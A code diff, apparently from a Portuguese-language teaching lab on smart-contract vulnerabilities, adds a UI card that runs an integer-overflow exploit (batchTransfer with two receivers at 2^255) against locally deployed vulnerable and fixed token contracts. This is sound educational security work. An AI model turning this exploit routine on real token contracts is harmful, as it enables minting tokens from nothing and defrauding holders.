@@ -149,7 +149,7 @@ async function refreshTreasury() {
     row.replaceChildren(...[`${k === cfg.mode ? '▶ ' : ''}${name}`, short(x.owner) + mine, x.balanceEth].map((c) => el('td', { textContent: c })));
   }
 }
-function setWallet(w) { wallet = w; $('acct').textContent = w.address; refreshBalance().catch(() => {}); refreshTreasury(); loadPhishing(); refreshPhishing(); refreshReentrancy(); log(`Carteira: ${w.address}`, 'ok'); }
+function setWallet(w) { wallet = w; $('acct').textContent = w.address; refreshBalance().catch(() => {}); refreshTreasury(); loadPhishing(); refreshPhishing(); refreshReentrancy(); refreshLab(); log(`Carteira: ${w.address}`, 'ok'); }
 async function connectMM() {
   if (!window.ethereum) return toast('MetaMask não encontrado neste navegador');
   const chainId = '0x' + cfg.chainId.toString(16);
@@ -285,13 +285,79 @@ async function attackReentrancy() {
   refreshBalance().catch(() => {}); refreshReentrancy();
 }
 
+// ---- ataques 4 a 12: um card generico por ataque, dirigido pela tabela ATTACKS.
+// rows() devolve [quem, endereco, valor] por linha; steps[] sao os botoes (run recebe o log do card).
+// Alvos que "se gastam" sao criados de novo por execucao; os fixos vem de cfg.lab (Deploy.s.sol).
+const callData = (abi, fn, args = []) => new ethers.Interface(abi).encodeFunctionData(fn, args);
+const readUint = async (to, abi, fn, args = []) => BigInt(await rpc('eth_call', [{ to, data: callData(abi, fn, args) }, 'latest']));
+// simula (eth_call), mostra o motivo do revert e envia com gas fixo: a tx e minerada mesmo revertendo
+async function simulateAndSend(to, data, log, gas = '0x30d40') {
+  try { await rpc('eth_call', [{ from: wallet.address, to, data }, 'latest']); log('Simulação (eth_call): passaria.', 'ok'); }
+  catch (e) { log(`Simulação (eth_call): REVERTE → ${e.message}`, 'err'); }
+  const hash = await wallet.send({ to, data, gas });
+  log(`Tx enviada: ${hash}`); return waitReceipt(hash, log);
+}
+const lab = {}; // estado por ataque (so memoria da aba)
+const BATCH_ABI = ['function batchTransfer(address[] receivers, uint256 value)', 'function balanceOf(address) view returns (uint256)'];
+const HALF = 2n ** 255n;
+const ATTACKS = {
+  overflow: {
+    title: '🔢 Overflow em unchecked (batchTransfer)',
+    text: 'O token calcula o total do lote com `unchecked`: receptores × valor. Com 2 receptores e valor 2^255, o total é 2^256, que estoura e vira 0. O `require(saldo >= 0)` passa mesmo com saldo zero e cada receptor ganha 2^255 do nada. Na versão corrigida a conta é checada e a transação reverte (Panic 0x11).',
+    target: () => cfg.lab?.unchecked?.[cfg.mode],
+    async rows() {
+      const t = this.target(); if (!t) return [['token', '—', 'sem alvo: reimplante os contratos (./lab/lab.sh)']];
+      const bal = async (a) => { const v = await readUint(t, BATCH_ABI, 'balanceOf', [a]); return v === HALF ? '2^255 (criado do nada)' : v.toString(); };
+      return [['token', short(t), cfg.mode === 'vulnerable' ? 'UncheckedBatchToken' : 'UncheckedBatchTokenFixed'],
+        ['meu saldo', short(wallet?.address ?? '0x' + '0'.repeat(40)), wallet ? await bal(wallet.address) : '—'],
+        ['receptor 1 do último ataque', lab.overflow ? short(lab.overflow[0]) : '—', lab.overflow ? await bal(lab.overflow[0]) : 'clique em "Atacar"']];
+    },
+    steps: [{ label: 'Atacar: batchTransfer([r1, r2], 2^255) sem ter saldo', async run(log) {
+      const t = this.target(); if (!t) throw new Error('alvo não implantado: reimplante os contratos (./lab/lab.sh)');
+      const receivers = [ethers.Wallet.createRandom().address, ethers.Wallet.createRandom().address]; // novos a cada clique: balanceOf += valor tambem e checado
+      lab.overflow = receivers;
+      log('Meu saldo no token é 0. Mando um lote de 2 receptores com 2^255 cada.');
+      if (cfg.mode === 'vulnerable') {
+        log('Conta do contrato: total = 2 × 2^255 = 2^256, que não cabe em uint256 e vira 0 dentro do `unchecked`.');
+        log('Depois, require(0 >= 0) passa e balanceOf[eu] -= 0. Cada receptor recebe 2^255 sem que ninguém perca nada.');
+      } else log('Versão corrigida: o total é calculado sem `unchecked`, então 2 × 2^255 estoura e o próprio Solidity (0.8+) reverte.');
+      const r = await simulateAndSend(t, callData(BATCH_ABI, 'batchTransfer', [receivers, HALF]), log);
+      log(r.status === '0x1' ? 'Explorado: tokens criados do nada.' : 'Bloqueado: a aritmética checada reverteu (Panic 0x11: overflow).', r.status === '0x1' ? 'err' : 'ok');
+    } }],
+  },
+};
+function renderLab() {
+  const box = $('lab-attacks'); if (!box || box.childElementCount) return;
+  for (const [id, a] of Object.entries(ATTACKS)) {
+    box.append(el('section', { className: 'treasury', id: `lab-${id}` },
+      el('h3', { textContent: a.title }), el('p', {}, el('small', { textContent: a.text })),
+      el('table', { id: `lab-${id}-rows` }),
+      ...a.steps.map((s, i) => el('button', { type: 'button', className: 'bad', textContent: s.label, onclick: () => runStep(id, i) })),
+      el('pre', { className: 'mono', id: `lab-${id}-log` })));
+  }
+}
+async function refreshLab() {
+  if (cfg.payment !== 'chain') return;
+  for (const [id, a] of Object.entries(ATTACKS)) {
+    const t = $(`lab-${id}-rows`); if (!t) continue;
+    const rows = await a.rows().catch((e) => [['erro', '—', e.message]]);
+    t.replaceChildren(el('tr', {}, ...['Quem', 'Endereço', 'Valor'].map((h) => el('th', { textContent: h }))), ...rows.map((r) => el('tr', {}, ...r.map((c) => el('td', { textContent: c })))));
+  }
+}
+async function runStep(id, i) {
+  if (!wallet) return toast('Conecte uma carteira');
+  const l = $(`lab-${id}-log`), log = (m, cls = '') => l.prepend(el('div', { className: cls, textContent: `[${new Date().toLocaleTimeString()}] ${m}` }));
+  try { await ATTACKS[id].steps[i].run.call(ATTACKS[id], log); } catch (e) { log(`Cancelado/erro: ${e.message}`, 'err'); }
+  refreshBalance().catch(() => {}); refreshLab();
+}
+
 if ($('connect-mm')) {
   fetch('/api/config').then((r) => r.json()).then((c) => {
     cfg = c; $('mode').value = c.mode;
-    if (c.payment !== 'chain') { $('wallet').hidden = true; $('treasury-box').hidden = true; $('phishing-box').hidden = true; $('reentrancy-box').hidden = true; $('pay').hidden = true; document.querySelector('details').open = true; return; }
-    refreshTreasury(); refreshPhishing(); refreshReentrancy(); setInterval(() => { refreshTreasury().catch(() => {}); refreshPhishing().catch(() => {}); refreshReentrancy().catch(() => {}); refreshBalance().catch(() => {}); }, 5000);
+    if (c.payment !== 'chain') { $('wallet').hidden = true; $('treasury-box').hidden = true; $('phishing-box').hidden = true; $('reentrancy-box').hidden = true; $('lab-attacks').hidden = true; $('pay').hidden = true; document.querySelector('details').open = true; return; }
+    renderLab(); refreshTreasury(); refreshPhishing(); refreshReentrancy(); refreshLab(); setInterval(() => { refreshTreasury().catch(() => {}); refreshPhishing().catch(() => {}); refreshReentrancy().catch(() => {}); refreshLab().catch(() => {}); refreshBalance().catch(() => {}); }, 5000);
   });
-  $('mode').onchange = async () => { await api('/api/mode', { mode: $('mode').value }); cfg.mode = $('mode').value; toast(`Contratos ${cfg.mode === 'vulnerable' ? 'vulneráveis' : 'corrigidos'}`); refreshTreasury(); loadPhishing(); refreshPhishing(); lastAttacker = null; refreshReentrancy(); };
+  $('mode').onchange = async () => { await api('/api/mode', { mode: $('mode').value }); cfg.mode = $('mode').value; toast(`Contratos ${cfg.mode === 'vulnerable' ? 'vulneráveis' : 'corrigidos'}`); refreshTreasury(); loadPhishing(); refreshPhishing(); lastAttacker = null; refreshReentrancy(); refreshLab(); };
   $('connect-mm').onclick = () => connectMM().catch((e) => toast(e.message));
   $('gen-wallet').onclick = () => useGenerated().catch((e) => toast(e.message));
   $('attack').onclick = attack;
